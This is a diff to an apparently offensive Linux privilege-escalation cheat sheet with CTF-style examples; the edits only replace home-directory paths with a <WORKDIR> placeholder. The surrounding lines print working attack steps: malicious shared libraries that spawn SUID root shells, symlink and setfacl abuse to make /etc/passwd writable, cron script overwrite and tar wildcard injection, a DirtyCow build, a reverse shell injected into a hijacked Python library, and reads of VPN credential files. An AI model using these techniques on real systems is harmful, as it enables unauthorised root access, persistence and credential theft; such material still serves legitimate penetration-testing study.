@@ -108,8 +108,8 @@ export PATH=/tmp:$PATH
 strace /usr/local/bin/suid-so 2>&1 | grep -i -E "open|access|no such file"
 
 # Create the missing .so file
-mkdir -p /home/user/.config
-cat > /home/user/.config/libcalc.c << 'EOF'
+mkdir -p <WORKDIR>/.config
+cat > <WORKDIR>/.config/libcalc.c << 'EOF'
 #include <stdio.h>
 #include <stdlib.h>
 static void inject() __attribute__((constructor));
@@ -117,7 +117,7 @@ void inject() {
     system("cp /bin/bash /tmp/bash && chmod +s /tmp/bash && /tmp/bash -p");
 }
 EOF
-gcc -shared -o /home/user/.config/libcalc.so -fPIC /home/user/.config/libcalc.c
+gcc -shared -o <WORKDIR>/.config/libcalc.so -fPIC <WORKDIR>/.config/libcalc.c
 ```
 
 **Example — SUID `jjs` (Nashorn) — Mango (Medium):**
@@ -466,9 +466,9 @@ If a `sudo` rule runs `setfacl` (or a script that calls it) and accepts a user-c
 ```bash
 sudo -l
 # (root) NOPASSWD: /opt/acl.sh
-# script: setfacl -m "u:$1:$2" "/home/mtz/$3"
+# script: setfacl -m "u:$1:$2" "<WORKDIR>/$3"
 
-ln -s /etc/passwd /home/mtz/passwd
+ln -s /etc/passwd <WORKDIR>/passwd
 sudo /opt/acl.sh mtz rwx passwd
 # /etc/passwd is now writable by mtz
 openssl passwd -1 hacker
@@ -525,8 +525,8 @@ find / -writable -type f 2>/dev/null | grep -v proc
 **Example — overwrite a world-writable cron script:**
 
 ```bash
-echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
-chmod +x /home/user/overwrite.sh
+echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > <WORKDIR>/overwrite.sh
+chmod +x <WORKDIR>/overwrite.sh
 # Wait for cron to run, then:
 /tmp/bash -p
 ```
@@ -534,10 +534,10 @@ chmod +x /home/user/overwrite.sh
 **Example — wildcard injection in cron (tar):**
 
 ```bash
-# cron runs: tar czf /tmp/backup.tar.gz /home/user/*
-echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/runme.sh
-touch /home/user/--checkpoint=1
-touch '/home/user/--checkpoint-action=exec=sh runme.sh'
+# cron runs: tar czf /tmp/backup.tar.gz <WORKDIR>/*
+echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > <WORKDIR>/runme.sh
+touch <WORKDIR>/--checkpoint=1
+touch '<WORKDIR>/--checkpoint-action=exec=sh runme.sh'
 # Wait for cron to run:
 /tmp/bash -p
 ```
@@ -753,7 +753,7 @@ uname -r
 cat /proc/version
 
 # DirtyCow (CVE-2016-5195) — kernel 2.6.22 to 3.x/4.x
-gcc -pthread /home/user/tools/dirtycow/c0w.c -o c0w
+gcc -pthread <WORKDIR>/tools/dirtycow/c0w.c -o c0w
 ./c0w
 passwd  # now runs as root
 ```
@@ -1023,7 +1023,7 @@ find / -group <target_group> -type f 2>/dev/null
 
 # Check if a cron/sudo script imports a writable library
 # e.g. /usr/lib/python3.8/shutil.py is writable by group 'death'
-# and /home/morpheus/restore.py imports shutil and runs via cron as morpheus
+# and <WORKDIR>/restore.py imports shutil and runs via cron as morpheus
 
 # Inject a reverse shell at the top of shutil.py:
 import socket,subprocess,os
@@ -1039,7 +1039,7 @@ subprocess.call(["/bin/sh","-i"])
 
 ```bash
 # Config files
-cat /home/user/myvpn.ovpn
+cat <WORKDIR>/myvpn.ovpn
 cat /etc/openvpn/auth.txt
 
 # Bash history
@@ -1316,14 +1316,14 @@ ldconfig -p | grep <libname>
 Case A, writable ld.so.conf.d entry: point the loader at a writable dir, drop a malicious lib with the same soname, wait for root/ldconfig.
 
 ```bash
-echo "/home/me/lib" | sudo tee /etc/ld.so.conf.d/privesc.conf   # or you already have write here
+echo "<WORKDIR>/lib" | sudo tee /etc/ld.so.conf.d/privesc.conf   # or you already have write here
 # build malicious lib exporting the same symbol the binary calls
-cat > /home/me/lib/libcustom.c <<'EOF'
+cat > <WORKDIR>/lib/libcustom.c <<'EOF'
 #include <stdlib.h>
 void vuln_func(void){ setuid(0); setgid(0);
   system("cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash"); }
 EOF
-gcc -shared -fPIC -Wl,-soname,libcustom.so -o /home/me/lib/libcustom.so /home/me/lib/libcustom.c
+gcc -shared -fPIC -Wl,-soname,libcustom.so -o <WORKDIR>/lib/libcustom.so <WORKDIR>/lib/libcustom.c
 # after ldconfig/reboot, once the SUID/root binary runs:  /tmp/rootbash -p
 ```
 
